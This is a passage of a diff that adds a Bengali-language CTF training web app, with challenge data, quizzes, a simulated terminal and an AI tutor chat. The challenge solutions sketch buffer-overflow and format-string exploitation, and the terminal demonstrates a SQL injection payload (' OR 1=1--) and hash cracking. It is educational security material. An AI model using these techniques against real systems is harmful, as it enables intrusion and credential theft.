+  solution:["$ file image.jpg → দেখবে ZIP বা অন্য কিছু","$ cp image.jpg image.zip","$ unzip image.zip → flag.txt পাবে"],
+  hints:["file command দিয়ে আসল type দেখো","xxd দিয়ে magic bytes দেখো","PK মানে ZIP ফাইল"],
+  flag:"FLAG{magic_bytes_trick}"
+},
+{ id:"cf3", topic:"forensics", name:"Packet Hunt", pts:150, diff:"medium", cat:"Forensics",
+  desc:".pcap file-এ HTTP traffic-এ flag আছে।",
+  scenario:`file: capture.pcap\n\nWireshark দিয়ে analyze করো।`,
+  solution:["Wireshark দিয়ে open করো","Filter: http","POST request খোঁজো","Follow TCP Stream → flag দেখো"],
+  hints:["http filter দাও","POST request-এ flag থাকতে পারে","Follow TCP Stream করো"],
+  flag:"FLAG{packet_analysis_win}"
+},
+// REVERSE
+{ id:"cr1", topic:"re", name:"Strings Hunt", pts:75, diff:"easy", cat:"RE",
+  desc:"binary-তে strings দিয়ে hidden flag খোঁজো।",
+  scenario:`file: crackme\n\n$ ./crackme\nEnter password: ???`,
+  solution:["$ strings ./crackme | grep -i flag","বা: $ strings ./crackme | grep CTF","Flag directly পাওয়া যাবে"],
+  hints:["strings command দাও","grep দিয়ে flag খোঁজো","-i মানে case-insensitive"],
+  flag:"FLAG{strings_are_easy}"
+},
+{ id:"cr2", topic:"re", name:"Password Check", pts:100, diff:"medium", cat:"RE",
+  desc:"ltrace দিয়ে strcmp-এর মধ্যে password খোঁজো।",
+  scenario:`file: passwd_check\n\n$ ./passwd_check\nPassword: ???\nWrong!`,
+  solution:["$ ltrace ./passwd_check","strcmp() call দেখো","দ্বিতীয় argument = সঠিক password","সেটা দিয়ে run করো"],
+  hints:["ltrace দিয়ে library calls দেখো","strcmp এর arguments দেখো","সঠিক password সেখানে থাকবে"],
+  flag:"FLAG{ltrace_magic}"
+},
+// BINARY
+{ id:"cb1", topic:"binary", name:"Simple Overflow", pts:100, diff:"medium", cat:"Binary",
+  desc:"Buffer overflow করে win() function call করো।",
+  scenario:`file: bof_simple\n\n$ ./bof_simple\nInput: ???\n\nwin() function আছে যা flag দেয়।`,
+  solution:["$ python3 -c \"print('A'*50)\" | ./bof_simple","Segfault আসলে offset খুঁজো","win() address বের করো: nm bof_simple | grep win","Exploit করো: 'A'*offset + win_addr"],
+  hints:["অনেক A দাও → segfault","offset বের করো cyclic pattern দিয়ে","win() function-এর address দরকার"],
+  flag:"FLAG{buffer_overflow_pwned}"
+},
+{ id:"cb2", topic:"binary", name:"Format String Leak", pts:150, diff:"hard", cat:"Binary",
+  desc:"Format string দিয়ে stack থেকে flag leak করো।",
+  scenario:`file: fmt_vuln\n\n$ ./fmt_vuln\nEnter text: ???\nYou said: ???`,
+  solution:["$ ./fmt_vuln → %x.%x.%x দাও","Stack values leak হবে","%s দিয়ে string read করো","Flag stack-এ আছে"],
+  hints:["%x দিয়ে stack leak করো","বিভিন্ন position চেষ্টা করো: %1$x, %2$x...","%s দিয়ে string পড়ো"],
+  flag:"FLAG{format_string_leak}"
+}
+];
+
+// ══════════════════════════════════════════════════
+//  STATE
+// ══════════════════════════════════════════════════
+let state = {
+  topic: 'web', mode: 'learn',
+  lesson: 0, step: 0, level: 'foundation',
+  xp: 0, doneLessons: new Set(), solvedChallenges: new Set(),
+  curChallenge: null, hintsShown: 0
+};
+const TOPIC_KEYS = ['web','crypto','forensics','re','binary','tools'];
+
+// ══════════════════════════════════════════════════
+//  XP & LEVEL
+// ══════════════════════════════════════════════════
+function addXP(n) {
+  state.xp += n;
+  document.getElementById('xpNum').textContent = state.xp;
+  const pct = Math.min(100, (state.xp % 500) / 5);
+  document.getElementById('xpBar').style.width = pct + '%';
+  const lv = Math.floor(state.xp / 500) + 1;
+  document.getElementById('lvlBadge').textContent = 'LV ' + lv;
+}
+
+// ══════════════════════════════════════════════════
+//  TOPIC SWITCH
+// ══════════════════════════════════════════════════
+function switchTopic(i, el) {
+  state.topic = TOPIC_KEYS[i];
+  state.lesson = 0; state.step = 0; state.curChallenge = null;
+  document.querySelectorAll('.ttab').forEach(t => t.classList.remove('active'));
+  el.classList.add('active');
+  buildSidebar(); buildPanel();
+}
+
+// ══════════════════════════════════════════════════
+//  MODE
+// ══════════════════════════════════════════════════
+function setMode(m) {
+  state.mode = m; state.curChallenge = null;
+  ['learn','challenge','terminal','progress'].forEach(x => {
+    const el = document.getElementById('m' + x.charAt(0).toUpperCase() + x.slice(1));
+    if (el) el.classList.toggle('active', x === m);
+  });
+  buildSidebar(); buildPanel();
+}
+
+// ══════════════════════════════════════════════════
+//  SIDEBAR
+// ══════════════════════════════════════════════════
+function buildSidebar() {
+  const sb = document.getElementById('sidebar');
+  sb.innerHTML = '';
+  if (state.mode === 'learn' && state.topic !== 'tools') {
+    sb.innerHTML = '<div class="sb-hd">LESSONS</div>';
+    const lessons = DATA[state.topic]?.lessons || [];
+    lessons.forEach((l, i) => {
+      const done = state.doneLessons.has(l.id);
+      const d = document.createElement('div');
+      d.className = 'sb-item' + (i === state.lesson ? ' active' : '') + (done ? ' done' : '');
+      d.innerHTML = `<div class="sb-dot"></div><span style="flex:1">${l.title}</span><span style="font-size:9px;color:var(--muted2);font-family:var(--font-mono)">${l.level.slice(0,3).toUpperCase()}</span>`;
+      d.onclick = () => { state.lesson = i; state.step = 0; buildSidebar(); buildPanel(); };
+      sb.appendChild(d);
+    });
+  } else if (state.mode === 'challenge') {
+    sb.innerHTML = '<div class="sb-hd">TOPICS</div>';
+    TOPIC_KEYS.filter(k => k !== 'tools').forEach(k => {
+      const total = CHALLENGES.filter(c => c.topic === k).length;
+      const solved = CHALLENGES.filter(c => c.topic === k && state.solvedChallenges.has(c.id)).length;
+      const d = document.createElement('div');
+      d.className = 'sb-item' + (k === state.topic ? ' active' : '');
+      d.innerHTML = `<div class="sb-dot"></div><span style="flex:1">${DATA[k]?.name.split(' ')[0] || k}</span><span class="sb-meta">${solved}/${total}</span>`;
+      d.onclick = () => {
+        state.topic = k; state.curChallenge = null;
+        document.querySelectorAll('.ttab').forEach((t, i) => t.classList.toggle('active', TOPIC_KEYS[i] === k));
+        buildSidebar(); buildPanel();
+      };
+      sb.appendChild(d);
+    });
+  } else {
+    sb.innerHTML = '<div class="sb-hd">MENU</div>';
+    [['📚','Learn Mode'],['🏆','Challenges'],['💻','Terminal'],['📊','Progress']].forEach(([ic, nm]) => {
+      const d = document.createElement('div');
+      d.className = 'sb-item';
+      d.innerHTML = `${ic} ${nm}`;
+      sb.appendChild(d);
+    });
+  }
+}
+
+// ══════════════════════════════════════════════════
+//  PANEL ROUTER
+// ══════════════════════════════════════════════════
+function buildPanel() {
+  if (state.topic === 'tools') { buildToolsPanel(); return; }
+  if (state.mode === 'learn') buildLearnPanel();
+  else if (state.mode === 'challenge') buildChallengePanel();
+  else if (state.mode === 'terminal') buildTerminalPanel();
+  else buildProgressPanel();
+}
+
+// ══════════════════════════════════════════════════
+//  LEARN PANEL
+// ══════════════════════════════════════════════════
+function buildLearnPanel() {
+  const p = document.getElementById('panel');
+  const tdata = DATA[state.topic];
+  if (!tdata) { p.innerHTML = '<p style="color:var(--muted)">Coming soon...</p>'; return; }
+  const lessons = tdata.lessons;
+  const l = lessons[state.lesson];
+  const totalSteps = l.steps.length + 1; // +quiz
+
+  // Level pills
+  const levels = [...new Set(lessons.map(x => x.level))];
+  let pillsHTML = '<div class="level-pills">';
+  levels.forEach(lv => {
+    pillsHTML += `<div class="lp ${lv} ${lv === l.level ? 'active' : ''}">${lv === 'foundation' ? '🟢 Foundation' : lv === 'intermediate' ? '🟡 Intermediate' : '🔴 Advanced'}</div>`;
+  });
+  pillsHTML += '</div>';
+
+  // Step progress
+  let progHTML = '<div class="step-progress">';
+  for (let i = 0; i < totalSteps; i++) {
+    const cls = i < state.step ? 'done' : i === state.step ? 'active' : '';
+    progHTML += `<div class="sp-item"><div class="sp-dot ${cls}" onclick="goStep(${i})">${i < totalSteps - 1 ? i + 1 : 'Q'}</div>${i < totalSteps - 1 ? `<div class="sp-line ${i < state.step ? 'done' : ''}"></div>` : ''}</div>`;
+  }
+  progHTML += '</div>';
+
+  // Body
+  let body = '';
+  if (state.step < l.steps.length) {
+    const s = l.steps[state.step];
+    body = `<div class="card ${s.cl || 'g'}"><h3>// ${s.hd}</h3><p>${s.body}</p></div>`;
+    body += `<div class="step-nav">
+      <button class="btn" onclick="prevStep()" ${state.step === 0 ? 'disabled' : ''}>← আগে</button>
+      <button class="btn primary" onclick="nextStep()">পরের ধাপ →</button>
+      <span class="btn-info">ধাপ ${state.step + 1} / ${totalSteps}</span>
+    </div>`;
+  } else {
+    const q = l.quiz;
+    body = `<div class="quiz-wrap">
+      <div class="quiz-q">❓ ${q.q}</div>
+      <div class="quiz-opts" id="qopts">`;
+    q.opts.forEach((o, i) => {
+      body += `<div class="qopt" onclick="checkAns(this,${i},${q.ans})">${o}</div>`;
+    });
+    body += `</div><div class="quiz-res" id="qres"></div></div>`;
+    body += `<div class="step-nav"><button class="btn" onclick="prevStep()">← আগে</button><span class="btn-info">Quiz — ${totalSteps}/${totalSteps}</span></div>`;
+  }
+
+  p.innerHTML = `<div class="lesson-hd"><h2>${l.title} <span style="font-size:13px;font-weight:400;color:var(--muted);font-family:var(--font-mono)">${l.level}</span></h2><p>${l.sub}</p></div>${pillsHTML}${progHTML}${body}`;
+}
+
+function goStep(i) { state.step = i; buildPanel(); }
+function prevStep() { if (state.step > 0) { state.step--; buildPanel(); } }
+function nextStep() {
+  const l = DATA[state.topic].lessons[state.lesson];
+  if (state.step < l.steps.length) { state.step++; buildPanel(); }
+}
+
+function checkAns(el, i, ans) {
+  document.querySelectorAll('.qopt').forEach(o => o.style.pointerEvents = 'none');
+  const correct = i === ans;
+  el.classList.add(correct ? 'correct' : 'wrong');
+  if (!correct) document.querySelectorAll('.qopt')[ans].classList.add('correct');
+  const res = document.getElementById('qres');
+  res.style.display = 'block';
+  if (correct) {
+    res.style.color = 'var(--green)';
+    res.textContent = '✅ সঠিক! চমৎকার — +25 XP 🎉';
+    addXP(25);
+    const lid = DATA[state.topic].lessons[state.lesson].id;
+    state.doneLessons.add(lid);
+    setTimeout(() => {
+      const lessons = DATA[state.topic].lessons;
+      if (state.lesson < lessons.length - 1) { state.lesson++; state.step = 0; }
+      else { state.step = 0; }
+      buildSidebar(); buildPanel();
+    }, 1600);
+  } else {
+    res.style.color = 'var(--red)';
+    res.textContent = '❌ ভুল! আবার step গুলো পড়ো।';
+  }
+}
+
+// ══════════════════════════════════════════════════
+//  CHALLENGE PANEL
+// ══════════════════════════════════════════════════
+function buildChallengePanel() {
+  const p = document.getElementById('panel');
+  if (state.curChallenge) { buildChallengeDetail(p); return; }
+  const topicChs = CHALLENGES.filter(c => c.topic === state.topic);
+  let html = `<div class="lesson-hd"><h2>🏆 Challenges — ${DATA[state.topic]?.name || ''}</h2><p>প্রতিটা challenge solve করো, XP অর্জন করো</p></div><div class="ch-grid">`;
+  topicChs.forEach(c => {
+    const solved = state.solvedChallenges.has(c.id);
+    html += `<div class="ch-card ${c.diff} ${solved ? 'solved' : ''}" onclick="openChallenge('${c.id}')">
+      ${solved ? '<div class="ch-solved-tag">✅ SOLVED</div>' : ''}
+      <div class="ch-top"><div class="ch-name">${c.name}</div><div class="ch-pts">+${c.pts} XP</div></div>
+      <div class="ch-meta"><span class="diff-badge diff-${c.diff}">${c.diff.toUpperCase()}</span><span class="cat-badge">${c.cat}</span></div>
+      <div class="ch-desc">${c.desc}</div>
+    </div>`;
+  });
+  if (topicChs.length === 0) html += '<p style="color:var(--muted);font-size:13px;">এই topic-এর challenges আসছে...</p>';
+  html += '</div>';
+  p.innerHTML = html;
+}
+
+function openChallenge(id) {
+  state.curChallenge = CHALLENGES.find(c => c.id === id);
+  state.hintsShown = 0;
+  buildPanel();
+}
+
+function buildChallengeDetail(p) {
+  const c = state.curChallenge;
+  const solved = state.solvedChallenges.has(c.id);
+  let stepsHTML = c.solution.map((s, i) => `<div class="step-row"><div class="step-n">${i + 1}</div><div class="step-txt">${s}</div></div>`).join('');
+  p.innerHTML = `
+    <div class="ch-back" onclick="state.curChallenge=null;buildPanel()">← Challenge List</div>
+    <div class="lesson-hd">
+      <h2>${c.name} <span style="font-size:13px;color:var(--yellow);font-family:var(--font-mono)">+${c.pts} XP</span></h2>
+      <p>${c.desc}</p>
+    </div>
+    <div class="card c"><h3>// Scenario</h3><pre style="font-size:12px;line-height:1.7;white-space:pre-wrap;color:var(--text2);font-family:var(--font-mono)">${c.scenario}</pre></div>
+    <div class="card y"><h3>// Step-by-Step Solution</h3><div class="steps">${stepsHTML}</div></div>
+    <div class="card g" id="hintArea">
+      <h3>// Hints (${c.hints.length} available)</h3>
+      <div id="hintsBox" style="display:flex;flex-direction:column;gap:6px;margin-bottom:8px;"></div>
+      ${state.hintsShown < c.hints.length ? `<button class="btn" onclick="showHint()">💡 Hint দেখাও</button>` : '<p style="font-size:12px;color:var(--muted)">সব hints দেখা হয়েছে।</p>'}
+    </div>
+    ${solved
+      ? `<div style="background:rgba(57,211,83,.08);border:1px solid var(--green2);border-radius:8px;padding:12px;color:var(--green);font-size:13px;">✅ এই challenge আগেই solve করেছো!</div>`
+      : `<div class="card p"><h3>// Flag Submit</h3>
+          <p style="font-size:12px;color:var(--muted);margin-bottom:8px;">Solution অনুসরণ করে flag বের করো, নিচে submit করো:</p>
+          <div class="flag-row">
+            <input class="flag-inp" id="flagInp" placeholder="FLAG{...}" onkeydown="if(event.key==='Enter')submitFlag('${c.id}')"/>
+            <button class="btn primary" onclick="submitFlag('${c.id}')">SUBMIT</button>
+          </div>
+          <div class="flag-res" id="flagRes"></div>
+        </div>`
+    }`;
+  // restore hints
+  for (let i = 0; i < state.hintsShown; i++) appendHintEl(c.hints[i], i);
+}
+
+function appendHintEl(text, idx) {
+  const b = document.getElementById('hintsBox');
+  if (!b) return;
+  const d = document.createElement('div');
+  d.className = 'hint-reveal show';
+  d.textContent = `💡 Hint ${idx + 1}: ${text}`;
+  b.appendChild(d);
+}
+
+function showHint() {
+  const c = state.curChallenge;
+  if (state.hintsShown >= c.hints.length) return;
+  appendHintEl(c.hints[state.hintsShown], state.hintsShown);
+  state.hintsShown++;
+  const btn = document.querySelector('#hintArea .btn');
+  if (btn && state.hintsShown >= c.hints.length) btn.style.display = 'none';
+}
+
+function submitFlag(cid) {
+  const c = CHALLENGES.find(x => x.id === cid);
+  const inp = document.getElementById('flagInp').value.trim();
+  const res = document.getElementById('flagRes');
+  res.style.display = 'block';
+  const normalize = s => s.toLowerCase().replace(/\s/g, '');
+  if (normalize(inp) === normalize(c.flag)) {
+    res.className = 'flag-res ok';
+    res.textContent = `🎉 সঠিক! +${c.pts} XP অর্জন!`;
+    addXP(c.pts); state.solvedChallenges.add(cid);
+    setTimeout(() => { state.curChallenge = null; buildPanel(); }, 1800);
+  } else {
+    res.className = 'flag-res fail';
+    res.textContent = '❌ ভুল flag। Hint দেখো বা solution পড়ো।';
+  }
+}
+
+// ══════════════════════════════════════════════════
+//  TERMINAL PANEL
+// ══════════════════════════════════════════════════
+const TERM_RESPONSES = {
+  help: `<span class="term-line info">Available commands:</span>
+<span class="term-line out">  strings &lt;file&gt;   - Extract readable strings</span>
+<span class="term-line out">  file &lt;file&gt;     - Identify file type</span>
+<span class="term-line out">  xxd &lt;file&gt;      - Hex dump</span>
+<span class="term-line out">  base64 -d &lt;str&gt; - Decode Base64</span>
+<span class="term-line out">  rot13 &lt;str&gt;     - ROT13 decode</span>
+<span class="term-line out">  hash &lt;str&gt;      - MD5/SHA256 hash</span>
+<span class="term-line out">  crack &lt;hash&gt;    - Crack MD5 hash</span>
+<span class="term-line out">  sqltest &lt;input&gt; - SQL injection test</span>
+<span class="term-line out">  clear           - Clear terminal</span>`,
+  'strings secret.jpg': `<span class="term-line out">JFIF</span>
+<span class="term-line out">Exif</span>
+<span class="term-line out">Created with GIMP</span>
+<span class="term-line flag">FLAG{steg0_m4st3r_2024}</span>
+<span class="term-line out">IHDR</span>`,
+  'file secret.jpg': `<span class="term-line out">secret.jpg: <span style="color:var(--red)">Zip archive data</span>, at least v2.0 to extract</span>`,
+  'file image.png': `<span class="term-line out">image.png: PNG image data, 800 x 600, 8-bit/color RGB</span>`,
+  'xxd secret.jpg': `<span class="term-line out">00000000: <span style="color:var(--yellow)">50 4b 03 04</span> 14 00 00 00  08 00 a4 7e 51 58 00 00  |PK.........~QX..|</span>
+<span class="term-line out">00000010: 00 00 00 00 00 00 00 00  00 00 09 00 1c 00 66 6c  |..............fl|</span>`,
+  'sqltest normal': `<span class="term-line out">Query: SELECT * FROM users WHERE user='normal'</span>
+<span class="term-line out">Result: User not found.</span>`,
+  "sqltest ' OR 1=1--": `<span class="term-line out">Query: SELECT * FROM users WHERE user='' OR 1=1--'</span>
+<span class="term-line flag">⚡ SQL INJECTION SUCCESS! All users returned:</span>
+<span class="term-line flag">FLAG{sql_1nj3ct10n_w0rks}</span>
+<span class="term-line out">Users: admin, user1, user2, user3</span>`,
+  'clear': '__clear__'
+};
+
+function buildTerminalPanel() {
+  document.getElementById('panel').innerHTML = `
+    <div class="lesson-hd"><h2>💻 Interactive Terminal Simulator</h2><p>Real commands practice করো — type করো এবং Enter দাও</p></div>
+    <div class="terminal">
+      <div class="term-bar">
+        <div class="term-dots"><span class="rd"></span><span class="yd"></span><span class="gd"></span></div>
+        <div class="term-title">cyberlab@bd:~$ — Simulated Terminal</div>
+      </div>
+      <div class="term-body" id="termBody">
+        <div class="term-line info">CyberLab Terminal v1.0 — 'help' টাইপ করো commands দেখতে</div>
+        <div class="term-line info">সব commands simulate করা — safe practice environment 🔐</div>
+      </div>
+      <div class="term-inp-row">
+        <span class="term-prompt">cyberlab@bd:~$</span>
+        <input class="term-input" id="termInp" placeholder="command লেখো..." onkeydown="handleTerm(event)" autofocus/>
+      </div>
+    </div>
+    <div style="margin-top:10px;">
+      <div class="lesson-hd"><h2 style="font-size:14px;">🚀 Quick Commands — Click করো</h2></div>
+      <div style="display:flex;gap:6px;flex-wrap:wrap;margin-top:6px;">
+        ${['help','strings secret.jpg','file secret.jpg','xxd secret.jpg',"sqltest ' OR 1=1--",'base64 -d SGVsbG8=','rot13 Uryyb','hash md5 password','crack 5f4dcc3b5aa765d61d8327deb882cf99'].map(c =>
+          `<button class="btn" style="font-family:var(--font-mono);font-size:11px" onclick="runTermCmd('${c}')">${c}</button>`
+        ).join('')}
+      </div>
+    </div>`;
+}
+
+function appendTermLine(html) {
+  const b = document.getElementById('termBody');
+  if (!b) return;
+  b.insertAdjacentHTML('beforeend', html);
+  b.scrollTop = b.scrollHeight;
+}
+
+function runTermCmd(cmd) {
+  const inp = document.getElementById('termInp');
+  if (inp) inp.value = cmd;
+  execTermCmd(cmd);
+}
+
+function handleTerm(e) {
+  if (e.key === 'Enter') {
+    const inp = document.getElementById('termInp');
+    const cmd = inp.value.trim();
+    if (!cmd) return;
+    execTermCmd(cmd);
+    inp.value = '';
+  }
+}
+
+function execTermCmd(cmd) {
+  appendTermLine(`<div class="term-line cmd">cyberlab@bd:~$ ${cmd}</div>`);
+  if (cmd === 'clear') { document.getElementById('termBody').innerHTML = ''; return; }
+  const lower = cmd.toLowerCase();
+  let out = '';
+  if (TERM_RESPONSES[cmd]) { out = TERM_RESPONSES[cmd]; }
+  else if (lower.startsWith('base64 -d ')) {
+    const s = cmd.slice(10).trim().replace(/['"]/g,'');
+    try { out = `<span class="term-line out">Decoded: <span style="color:var(--green)">${atob(s)}</span></span>`; }
+    catch { out = `<span class="term-line err">Error: Invalid Base64</span>`; }
+  } else if (lower.startsWith('rot13 ')) {
+    const s = cmd.slice(6).trim();
+    const r = s.replace(/[a-zA-Z]/g, c => String.fromCharCode(c.charCodeAt(0) + (c.toLowerCase() < 'n' ? 13 : -13)));
+    out = `<span class="term-line out">ROT13: <span style="color:var(--green)">${r}</span></span>`;
+  } else if (lower.startsWith('hash md5 ')) {
+    out = `<span class="term-line out">MD5 simulation (use Python for real hashing)</span><span class="term-line info">import hashlib; hashlib.md5(b"${cmd.slice(9).trim()}").hexdigest()</span>`;
+  } else if (lower.startsWith('crack ')) {
+    const h = cmd.slice(6).trim();
+    const known = {'5f4dcc3b5aa765d61d8327deb882cf99':'password','21232f297a57a5a743894a0e4a801fc3':'admin','e10adc3949ba59abbe56e057f20f883e':'123456'};
+    if (known[h]) out = `<span class="term-line flag">✅ Cracked! Hash = "<span style="color:var(--green)">${known[h]}</span>"</span>`;
+    else out = `<span class="term-line out">Not found in database. Try crackstation.net</span>`;
+  } else if (lower === 'whoami') {
+    out = `<span class="term-line out">cyberlab</span>`;
+  } else if (lower === 'ls') {
+    out = `<span class="term-line out">secret.jpg &nbsp; crackme &nbsp; capture.pcap &nbsp; flag.enc &nbsp; README.txt</span>`;
+  } else if (lower === 'cat readme.txt') {
+    out = `<span class="term-line out">Welcome to CyberLab! Files for practice are here.</span><span class="term-line info">Hint: Try 'strings' and 'file' commands on the files.</span>`;
+  } else {
+    out = `<span class="term-line err">Command not found: ${cmd}. Try 'help'</span>`;
+  }
+  if (out) appendTermLine(out);
+}
+
+// ══════════════════════════════════════════════════
+//  TOOLS PANEL
+// ══════════════════════════════════════════════════
+function buildToolsPanel() {
+  const tools = [
+    { name:'CyberChef', url:'gchq.github.io/CyberChef', desc:'Encoding, decoding, hashing সব এক জায়গায়। Magic mode auto-detect করে!', cat:'Crypto' },
+    { name:'CrackStation', url:'crackstation.net', desc:'MD5, SHA1, SHA256 hash crack করো। Common passwords-এর database আছে।', cat:'Crypto' },
+    { name:'Ghidra', url:'ghidra.re', desc:'NSA-এর ফ্রি disassembler/decompiler। Binary analysis-এর জন্য সেরা।', cat:'RE' },
+    { name:'Wireshark', url:'wireshark.org', desc:'.pcap file network traffic analysis। Follow TCP Stream দিয়ে পুরো conversation দেখো।', cat:'Forensics' },
+    { name:'Volatility', url:'volatilityfoundation.org', desc:'Memory forensics framework। RAM dump থেকে process, password, network বের করো।', cat:'Forensics' },
+    { name:'Burp Suite', url:'portswigger.net/burp', desc:'Web security testing। HTTP intercept, repeater, scanner সব আছে।', cat:'Web' },
+    { name:'pwntools', url:'docs.pwntools.com', desc:'Binary exploit framework। CTF binary challenges-এর জন্য সেরা Python library।', cat:'Binary' },
+    { name:'Aperisolve', url:'aperisolve.fr', desc:'সব stego tools একসাথে। ছবি দাও — সব analysis হয়ে যায়।', cat:'Forensics' },
+    { name:'GTFObins', url:'gtfobins.github.io', desc:'Linux binary exploit করার technique। Privilege escalation CTF-এ কাজে লাগে।', cat:'Binary' },
+    { name:'HackTricks', url:'book.hacktricks.xyz', desc:'CTF cheatsheet সব topic-এ। কোনো technique ভুলে গেলে এখানে দেখো।', cat:'All' },
+    { name:'PicoCTF', url:'picoctf.org', desc:'Beginner-friendly CTF platform। Free account করো, practice করো।', cat:'Practice' },
+    { name:'TryHackMe', url:'tryhackme.com', desc:'Guided learning platform। Rooms complete করো, হাতে-কলমে শেখো।', cat:'Practice' },
+    { name:'RsaCtfTool', url:'github.com/RsaCtfTool', desc:'RSA attack automation। Small n, common attacks automatically করে।', cat:'Crypto' },
+    { name:'ExifTool', url:'exiftool.org', desc:'Metadata reader/writer। ছবির EXIF data read করো — GPS, device সব পাবে।', cat:'Forensics' },
+    { name:'stegonline', url:'stegonline.georgeom.net', desc:'Online LSB steganography tool। ছবির hidden bits দেখো।', cat:'Forensics' },
+  ];
+  const cats = [...new Set(tools.map(t => t.cat))];
+  let html = `<div class="lesson-hd"><h2>🔧 Cyber Security Tools</h2><p>CTF ও real-world security testing-এর জন্য সেরা tools</p></div>`;
+  cats.forEach(cat => {
+    html += `<div class="sb-hd" style="padding:10px 0 6px;font-size:11px;font-family:var(--font-mono);color:var(--muted2);text-transform:uppercase;letter-spacing:.8px">${cat}</div><div class="tools-grid">`;
+    tools.filter(t => t.cat === cat).forEach(t => {
+      html += `<div class="tool-card"><div class="tool-name">${t.name}</div><div class="tool-desc">${t.desc}</div><div class="tool-link">🔗 ${t.url}</div></div>`;
+    });
+    html += '</div>';
+  });
+  document.getElementById('panel').innerHTML = html;
+}
+
+// ══════════════════════════════════════════════════
+//  PROGRESS PANEL
+// ══════════════════════════════════════════════════
+function buildProgressPanel() {
+  const totalL = Object.values(DATA).reduce((a, t) => a + t.lessons.length, 0);
+  const totalC = CHALLENGES.length;
+  const doneL = state.doneLessons.size;
+  const doneC = state.solvedChallenges.size;
+  let html = `
+    <div class="lesson-hd"><h2>📊 তোমার Progress</h2><p>এখন পর্যন্ত কতটুকু শিখলে</p></div>
+    <div class="stat-grid">
+      <div class="stat-box"><div class="stat-val" style="color:var(--yellow)">${state.xp}</div><div class="stat-lbl">Total XP</div></div>
+      <div class="stat-box"><div class="stat-val" style="color:var(--cyan)">${doneL}/${totalL}</div><div class="stat-lbl">Lessons Done</div></div>
+      <div class="stat-box"><div class="stat-val" style="color:var(--green)">${doneC}/${totalC}</div><div class="stat-lbl">Challenges Solved</div></div>
+    </div>`;
+  Object.entries(DATA).forEach(([key, t]) => {
+    const tl = t.lessons.length;
+    const dl = t.lessons.filter(l => state.doneLessons.has(l.id)).length;
+    const tc = CHALLENGES.filter(c => c.topic === key).length;
+    const dc = CHALLENGES.filter(c => c.topic === key && state.solvedChallenges.has(c.id)).length;
+    const pct = tl > 0 ? Math.round((dl / tl) * 100) : 0;
+    const colors = {web:'var(--cyan)',crypto:'var(--green)',forensics:'var(--yellow)',re:'var(--orange)',binary:'var(--red)'};
+    html += `<div class="prog-row">
+      <div class="prog-top">
+        <div class="prog-name">${t.name}</div>
+        <div class="prog-meta">${dl}/${tl} lessons · ${dc}/${tc} challenges</div>
+      </div>
+      <div class="prog-track"><div class="prog-fill" style="width:${pct}%;background:${colors[key]||'var(--cyan)'}"></div></div>
+    </div>`;
+  });
+  document.getElementById('panel').innerHTML = html;
+}
+
+// ══════════════════════════════════════════════════
+//  AI CHAT
+// ══════════════════════════════════════════════════
+async function sendChat() {
+  const inp = document.getElementById('chatInp');
+  const btn = document.getElementById('askBtn');
+  const msg = inp.value.trim();
+  if (!msg || btn.disabled) return;
+  const msgs = document.getElementById('chatMsgs');
+  msgs.innerHTML += `<div class="cmsg user">${msg}</div>`;
+  inp.value = ''; btn.disabled = true;
+  const load = document.createElement('div');
+  load.className = 'cmsg loading'; load.textContent = 'ভাবছি...';
+  msgs.appendChild(load); msgs.scrollTop = msgs.scrollHeight;
+  const ctx = DATA[state.topic] ? `Student এখন "${DATA[state.topic].name}" → "${DATA[state.topic].lessons[state.lesson]?.title || ''}" পড়ছে।` : '';
+  try {
+    const r = await fetch('https://api.anthropic.com/v1/messages', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        model: 'claude-sonnet-4-20250514', max_tokens: 1000,
+        system: `তুমি একজন expert Cyber Security tutor। ${ctx}
+নিয়ম:
+- সবসময় বাংলায় উত্তর দাও (technical term বাংলায় explain করো)
+- সহজ ভাষায়, ৪-৬ লাইনের মধ্যে
+- ছোট example বা command দাও
+- উৎসাহ দাও
+- CTF-এর context-এ বলো`,
+        messages: [{ role: 'user', content: msg }]
+      })
+    });
+    const d = await r.json();
+    const reply = d.content?.map(b => b.text || '').join('') || 'উত্তর পেতে সমস্যা।';
+    load.className = 'cmsg ai'; load.textContent = reply;
+  } catch (e) {
+    load.className = 'cmsg ai'; load.textContent = 'সংযোগ সমস্যা। পাঠ থেকে পড়ো!';
+  }
+  btn.disabled = false; msgs.scrollTop = msgs.scrollHeight;
+}
+
+// ══════════════════════════════════════════════════
+//  INIT
+// ══════════════════════════════════════════════════
+buildSidebar();
+buildPanel();
+</script>
+</body>
+</html>
